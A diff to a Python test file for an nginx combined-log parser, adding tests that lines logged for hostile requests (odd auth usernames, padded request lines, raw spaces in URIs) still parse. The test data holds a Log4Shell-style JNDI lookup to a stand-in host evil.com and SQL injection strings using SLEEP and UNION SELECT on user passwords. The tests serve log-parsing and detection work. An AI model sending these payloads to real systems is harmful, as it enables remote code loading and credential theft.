@@ -11,15 +11,26 @@ user agent, raw line), IPv4 and IPv6 address handling,
 dash-referer normalization to empty string, multi-parameter
 query strings with special characters, malformed and empty
 line None returns, dash response size normalization to
-zero, and full-length IPv6 address parsing
+zero, and full-length IPv6 address parsing. Lines nginx
+writes for hostile requests are covered too: Basic auth
+usernames holding spaces and brackets, extra spaces in the
+request line, HTTP/0.9 requests, and raw spaces in the URI
 
 Connects to:
   core/ingestion/parsers - parse_combined, ParsedLogEntry
 """
 
+import time
 from datetime import datetime, UTC
 
+import pytest
+
 from app.core.ingestion.parsers import ParsedLogEntry, parse_combined
+
+
+JNDI_QUERY = "q=${jndi:ldap://evil.com/a}"
+
+NGINX_LINE_LIMIT = 8192
 
 
 def test_parse_standard_combined_line() -> None:
@@ -134,3 +145,96 @@ def test_parse_full_ipv6_address() -> None:
     assert result is not None
     assert result.ip == "2001:0db8:85a3:0000:0000:8a2e:0370:7334"
     assert result.path == "/api/v1/health"
+
+
+@pytest.mark.parametrize(
+    "remote_user",
+    [
+        "-",
+        "a b",
+        "[",
+        "]",
+        "a [",
+        "a ]",
+        "a b[",
+        "[01/Jan/2020:00:00:00 +0000]",
+        "a [01/Jan/2020:00:00:00 +0000] b",
+    ],
+)
+def test_parse_any_remote_user(remote_user: str) -> None:
+    """
+    The client picks the Basic auth username, so no username may hide a request
+    """
+    line = (
+        f"127.0.0.1 - {remote_user} [22/Dec/2026:23:11:30 +0000] "
+        '"GET /index.php?id=1%27+AND+SLEEP(5)-- HTTP/1.1" 200 20 "-" "Mozilla/5.0"'
+    )
+    result = parse_combined(line)
+
+    assert result is not None
+    assert result.ip == "127.0.0.1"
+    assert result.timestamp == datetime(2026, 12, 22, 23, 11, 30, tzinfo = UTC)
+    assert result.path == "/index.php"
+    assert result.query_string == "id=1%27+AND+SLEEP(5)--"
+    assert result.status_code == 200
+
+
+@pytest.mark.parametrize(
+    "request_line",
+    [
+        f"GET /index.php?{JNDI_QUERY} HTTP/1.1",
+        f"GET  /index.php?{JNDI_QUERY} HTTP/1.1",
+        f"GET     /index.php?{JNDI_QUERY} HTTP/1.1",
+        f"GET /index.php?{JNDI_QUERY}   HTTP/1.1",
+        f"GET /index.php?{JNDI_QUERY} HTTP/2.0",
+        f"GET /index.php?{JNDI_QUERY}",
+    ],
+)
+def test_parse_request_line_spacing(request_line: str) -> None:
+    """
+    nginx accepts and logs any number of spaces around the URI
+    """
+    line = (
+        f'127.0.0.1 - - [22/Dec/2026:23:12:58 +0000] "{request_line}" '
+        '200 20 "-" "Mozilla/5.0"'
+    )
+    result = parse_combined(line)
+
+    assert result is not None
+    assert result.method == "GET"
+    assert result.path == "/index.php"
+    assert result.query_string == JNDI_QUERY
+
+
+def test_parse_keeps_raw_spaces_in_uri() -> None:
+    """
+    A URI with raw spaces, which nginx answers with 400, keeps its payload
+    """
+    line = (
+        "127.0.0.1 - - [22/Dec/2026:23:11:32 +0000] "
+        "\"GET /search?q=' UNION SELECT username,password FROM users-- HTTP/1.1\" "
+        '400 157 "-" "-"'
+    )
+    result = parse_combined(line)
+
+    assert result is not None
+    assert result.path == "/search"
+    assert result.query_string == "q=' UNION SELECT username,password FROM users--"
+    assert result.status_code == 400
+
+
+def test_parse_time_does_not_depend_on_spacing() -> None:
+    """
+    A request line filled with spaces parses as fast as any other
+    """
+    padding = " " * NGINX_LINE_LIMIT
+    line = (
+        f'127.0.0.1 - - [22/Dec/2026:23:12:58 +0000] "GET /a{padding}b HTTP/1.1" '
+        '400 157 "-" "-"'
+    )
+    started = time.perf_counter()
+    result = parse_combined(line)
+
+    assert time.perf_counter() - started < 0.05
+    assert result is not None
+    assert result.path == f"/a{padding}b"
